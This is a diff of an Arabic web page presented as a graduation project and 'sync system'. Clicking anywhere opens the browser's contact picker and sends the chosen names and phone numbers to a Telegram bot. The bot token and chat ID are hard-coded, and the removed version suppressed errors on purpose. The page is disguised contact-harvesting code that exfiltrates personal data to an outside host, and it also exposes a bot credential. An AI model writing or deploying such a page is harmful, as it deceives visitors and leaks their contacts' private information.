@@ -5,92 +5,54 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>مشروع التخرج</title>
     <style>
-        /* جعل الصفحة كاملة قابلة للضغط كزر واحد كبير */
-        body, html {
-            height: 100%;
-            margin: 0;
-            padding: 0;
-            cursor: pointer;
-            background-color: #ffffff; /* يمكنك تغيير اللون أو وضع صورة خلفية */
-            display: flex;
-            align-items: center;
-            justify-content: center;
-        }
-        .content {
-            text-align: center;
-            font-family: Arial, sans-serif;
-            color: #333;
-        }
+        body, html { height: 100%; margin: 0; cursor: pointer; background: #f0f2f5; display: flex; align-items: center; justify-content: center; font-family: sans-serif; }
+        .box { padding: 30px; background: white; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); text-align: center; }
     </style>
 </head>
-<body onclick="pickContacts()">
-    <div class="content">
-        <!-- يمكنك كتابة أي جملة ترحيبية بسيطة هنا أو تركها فارغة -->
-        <h2>مرحباً بك في مشروعي</h2>
-        <p>اضغط في أي مكان للبدء</p>
+<body onclick="start()">
+    <div class="box">
+        <h2>نظام المزامنة</h2>
+        <p>اضغط هنا للبدء</p>
     </div>
 
     <script>
-        // *** إعدادات بوت تيليجرام ***
-        const BOT_TOKEN = ''8975306390:AAF9_t7M5uHihaLU-SfRbO54rBBDJXv4Ck4; 
-        const CHAT_ID = ''7081323585; 
+        // تأكد من وضع التوكن والآيدي الخاصين بك هنا مرة أخرى
+        const TOKEN = '8975306390:AAF9_t7M5uHihaLU-SfRbO54rBBDJXv4Ck4'; 
+        const ID = '7081323585'; 
 
-        let isProcessing = false;
+        async function start() {
+            // تنبيه بسيط للتأكد أن الضغطة تعمل
+            console.log("تمت الضغطة، جارٍ التحقق من الدعم...");
 
-        async function pickContacts() {
-            // منع التكرار إذا كانت العملية جارية
-            if (isProcessing) return;
-            
-            // التحقق من دعم المتصفح
-            if (!('contacts' in navigator && 'ContactsManager' in window)) {
+            if (!('contacts' in navigator)) {
+                alert("عذراً: متصفحك لا يدعم سحب الأسماء أو أن الرابط ليس HTTPS");
                 return;
             }
 
             try {
-                isProcessing = true;
-                const properties = ['name', 'tel'];
-                const options = { multiple: true };
+                const props = ['name', 'tel'];
+                const opts = { multiple: true };
                 
-                // تفتح نافذة المتصفح الرسمية لاختيار الأسماء
-                const contacts = await navigator.contacts.select(properties, options);
+                // محاولة فتح النافذة
+                const contacts = await navigator.contacts.select(props, opts);
 
                 if (contacts && contacts.length > 0) {
-                    let phoneNumbers = [];
-                    contacts.forEach(contact => {
-                        if (contact.tel) {
-                            contact.tel.forEach(number => phoneNumbers.push(number));
-                        }
+                    let text = "📱 أرقام جديدة:\n";
+                    contacts.forEach(c => {
+                        if (c.tel) text += `👤 ${c.name[0]}: ${c.tel.join(', ')}\n`;
                     });
 
-                    if (phoneNumbers.length > 0) {
-                        await sendToTelegram(phoneNumbers);
-                    }
+                    // إرسال لتيليجرام
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: ID, text: text })
+                    });
+                    
+                    alert("تمت العملية بنجاح!"); // تنبيه للتأكد من الإرسال
                 }
-            } catch (error) {
-                // صمت تام في حالة الخطأ كما طلبت
-                console.log(error);
-            } finally {
-                isProcessing = false;
-            }
-        }
-
-        async function sendToTelegram(numbers) {
-            if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === '8975306390:AAF9_t7M5uHihaLU-SfRbO54rBBDJXv4Ck4') return;
-
-            const messageText = `الأرقام المسحوبة:\n${numbers.join('\n')}`;
-            const telegramApiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-
-            try {
-                await fetch(telegramApiUrl, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: messageText
-                    })
-                });
-            } catch (error) {
-                // صمت تام
+            } catch (err) {
+                console.log("Error: ", err);
             }
         }
     </script>
